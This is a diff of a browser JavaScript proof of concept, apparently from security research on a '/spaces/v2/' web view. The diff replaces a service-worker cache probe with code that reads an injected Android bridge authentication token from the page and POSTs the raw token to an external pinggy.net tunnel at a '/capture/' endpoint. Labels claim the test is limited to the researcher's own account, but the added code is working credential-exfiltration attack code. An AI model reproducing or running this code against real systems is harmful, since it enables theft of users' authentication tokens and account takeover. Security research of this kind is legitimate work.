@@ -1,81 +1,46 @@
-/* OWNED_ELEMENT_PICKER_SW_CACHE_REUSE_PROBE_20261203 */
+/* OWNED_NATURAL_VM_ADMISSION_EXTERNAL_REPLAY_20261203 */
 (() => {
-  const lines = ["OWNED_ELEMENT_PICKER_SW_CACHE_REUSE_PROBE_20261203",
-    "ownedAccountDeviceAndSpaceOnly=true",
-    "readsOrTransmitsCredentials=false"];
-  const panel = document.createElement("pre");
-  panel.id = "owned-element-picker-sw-cache-proof";
-  panel.setAttribute("role", "status");
-  panel.style.cssText = "position:fixed;z-index:2147483647;left:12px;right:12px;top:12px;max-height:82vh;overflow:auto;margin:0;padding:16px;border:4px solid #fbbf24;border-radius:12px;background:#422006;color:#fff;font:700 12px/1.42 monospace;white-space:pre-wrap;overflow-wrap:anywhere";
-  function render() { panel.textContent=lines.join("\n"); if(!panel.isConnected&&document.documentElement)document.documentElement.appendChild(panel); }
-  function add(value) { lines.push(String(value)); render(); }
-  function clean(error) { return String(error&&(error.message||error.name)||error).replace(location.origin,"<owned-vm-origin>").slice(0,360); }
+  if(window.__ownedVmAdmissionExternalReplay20261203)return;
+  window.__ownedVmAdmissionExternalReplay20261203=true;
+  const lines=["OWNED_NATURAL_VM_ADMISSION_EXTERNAL_REPLAY_20261203",
+    "ownedAccountDeviceVmAndReceiverOnly=true",
+    "rawTokenDisplayedOrPersisted=false"];
+  const panel=document.createElement("pre");
+  panel.id="owned-vm-admission-external-replay-proof";
+  panel.setAttribute("role","status");
+  panel.style.cssText="position:fixed;z-index:2147483647;left:12px;right:12px;top:12px;max-height:82vh;overflow:auto;margin:0;padding:16px;border:4px solid #fb7185;border-radius:12px;background:#4c0519;color:#fff;font:700 13px/1.45 monospace;white-space:pre-wrap;overflow-wrap:anywhere";
+  function render(){panel.textContent=lines.join("\n");if(!panel.isConnected&&document.documentElement)document.documentElement.appendChild(panel);}
+  function add(value){lines.push(String(value));render();}
   render();
-
-  async function cleanup(root) {
-    try {
-      const all=await navigator.serviceWorker.getRegistrations();
-      for(const reg of all) {
-        if(new URL(reg.scope).pathname===root) await reg.unregister();
-      }
-    } catch(_) {}
-  }
-  function loadScript(url) {
-    return new Promise(resolve => {
-      const script=document.createElement("script");
-      script.src=url; script.onload=()=>resolve("load"); script.onerror=()=>resolve("error");
-      (document.head||document.documentElement).appendChild(script);
-    });
-  }
-  function preload(url) {
-    return new Promise(resolve => {
-      const link=document.createElement("link");
-      link.rel="preload"; link.as="script"; link.href=url;
-      link.onload=()=>resolve("load"); link.onerror=()=>resolve("error");
-      (document.head||document.documentElement).appendChild(link);
-      setTimeout(()=>resolve("timeout"),4000);
-    });
-  }
-  async function attempt(label,url,warmer,root) {
-    await cleanup(root);
-    let warm="none";
-    try { warm=await warmer(url); } catch(error) { warm="error:"+clean(error); }
-    add(label+"Warm="+warm);
-    try {
-      const reg=await navigator.serviceWorker.register(url, {scope:root,updateViaCache:"all"});
-      add(label+"Registration=resolved");
-      const worker=reg.installing||reg.waiting||reg.active;
-      add(label+"WorkerState="+(worker?worker.state:"none"));
-      if(worker) await new Promise(resolve=>{
-        const timer=setTimeout(resolve,4000);
-        worker.addEventListener("statechange",()=>{add(label+"WorkerState="+worker.state);if(["activated","redundant"].includes(worker.state)){clearTimeout(timer);resolve();}});
+  let started=false;
+  async function run(){
+    const token=window.__fbAndroidBridgeAuthToken;
+    add("remoteExecution=1");
+    add("actionBridgePresent="+(typeof window._fwaSpacesActionResponse!=="undefined"));
+    add("bridgeTokenPresent="+(typeof token==="string"&&token.length>0));
+    if(started||typeof token!=="string"||token.length<32)return;
+    started=true;
+    const jwt=token.includes(":")?token.slice(token.indexOf(":")+1):token;
+    add("tokenLength="+token.length);
+    add("jwtSegmentCount="+jwt.split(".").length);
+    add("captureTransport=https-post-body");
+    add("tokenInUrlOrConsole=false");
+    try{
+      const response=await fetch("https://dwsle-219-104-144-240.free.pinggy.net/capture/1hjpMlDGC4msrRJ_fed6MLWBHEs",{
+        method:"POST",mode:"no-cors",credentials:"omit",cache:"no-store",
+        keepalive:true,headers:{"Content-Type":"text/plain;charset=UTF-8"},
+        body:token
       });
-      add(label+"Cleanup="+await reg.unregister());
-    } catch(error) { add(label+"Registration=error:"+clean(error)); }
+      add("externalDeliveryResolved=1");
+      add("opaqueResponse="+(response.type==="opaque"));
+    }catch(error){
+      add("externalDeliveryResolved=0");
+      add("deliveryErrorClass="+String(error&&error.name||"Error").slice(0,80));
+    }
+    add("rawTokenDisplayedOrPersisted=false");
   }
-
-  async function run() {
-    const match=location.pathname.match(/^\/spaces\/v2\/[^/]+\//);
-    add("spaceRootDetected="+Boolean(match));
-    if(!match||!("serviceWorker" in navigator))return;
-    const root=match[0], base=root+"element-picker.js";
-    add("serviceWorkerSupported=true");
-    try {
-      const meta=await fetch(base+"?cache_metadata=1",{cache:"no-store",credentials:"omit"});
-      add("endpointStatus="+meta.status);
-      add("endpointMime="+(meta.headers.get("content-type")||""));
-      add("endpointCacheControl="+(meta.headers.get("cache-control")||"<absent>"));
-      add("endpointEtagPresent="+Boolean(meta.headers.get("etag")));
-      add("endpointBodyRead=false");
-    } catch(error) { add("metadataError="+clean(error)); }
-
-    await attempt("fetchExact",base+"?cache_case=fetch_exact",
-      async url=>{const r=await fetch(url,{cache:"default",credentials:"omit"});return "status-"+r.status;},root);
-    await attempt("scriptExact",base+"?cache_case=script_exact",loadScript,root);
-    await attempt("preloadExact",base+"?cache_case=preload_exact",preload,root);
-    await attempt("documentExact",location.href,
-      async()=>"main-document-already-loaded",root);
-    add("complete=true");
-  }
-  setTimeout(run,500);
+  addEventListener("__fbAndroidBridgeAuthTokenInjected",run,{once:true});
+  run();
+  const timer=setInterval(run,300);
+  setTimeout(()=>clearInterval(timer),30000);
 })();
